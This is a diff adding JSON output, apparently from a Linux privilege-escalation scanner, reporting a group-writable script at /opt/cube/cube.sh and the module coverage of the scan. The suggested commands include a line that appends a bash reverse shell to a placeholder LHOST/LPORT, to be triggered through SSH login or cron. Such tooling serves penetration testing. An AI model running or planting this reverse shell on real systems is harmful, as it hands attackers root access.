@@ -1,0 +1,64 @@
+{
+  "os": "linux",
+  "total": 1,
+  "findings": [
+    {
+      "type": "writable_exec_script",
+      "severity": "HIGH",
+      "description": "Group-writable executable script in system directory — may be called by root",
+      "script_path": "/opt/cube/cube.sh",
+      "commands": [
+        "cat /etc/update-motd.d/* 2>/dev/null | grep -F '/opt/cube/cube.sh'",
+        "grep -r '/opt/cube/cube.sh' /etc/cron* /etc/rc* /etc/init.d/ 2>/dev/null",
+        "# If called by root — append a reverse shell:",
+        "echo 'bash -i >& /dev/tcp/LHOST/LPORT 0>&1' >> /opt/cube/cube.sh",
+        "# Then trigger by SSHing in or waiting for cron/service restart"
+      ],
+      "primary_command": [
+        "echo 'bash -i >& /dev/tcp/LHOST/LPORT 0>&1' >> /opt/cube/cube.sh"
+      ],
+      "other_commands": [
+        "cat /etc/update-motd.d/* 2>/dev/null | grep -F '/opt/cube/cube.sh'",
+        "grep -r '/opt/cube/cube.sh' /etc/cron* /etc/rc* /etc/init.d/ 2>/dev/null",
+        "# If called by root — append a reverse shell:",
+        "# Then trigger by SSHing in or waiting for cron/service restart"
+      ],
+      "certainty": "conditional"
+    }
+  ],
+  "schema_version": 2,
+  "tool_version": "1.0.0",
+  "coverage": {
+    "sections_parsed": 2,
+    "modules_total": 30,
+    "modules_matched": 11,
+    "modules_without_section": [
+      "sudo",
+      "sudo_cve",
+      "suid",
+      "capabilities",
+      "doas",
+      "cron",
+      "shadow_readable",
+      "path_hijack",
+      "pythonpath",
+      "ld_preload",
+      "nfs",
+      "logrotate",
+      "mysql_udf",
+      "docker_sock",
+      "credentials",
+      "service_binary",
+      "ssh_keys",
+      "screen_exploit",
+      "kernel_exploit"
+    ],
+    "truncated_suspicion": false
+  },
+  "gtfobins": {
+    "source": "",
+    "snapshot_date": "",
+    "entries": 426,
+    "notes": ""
+  }
+}
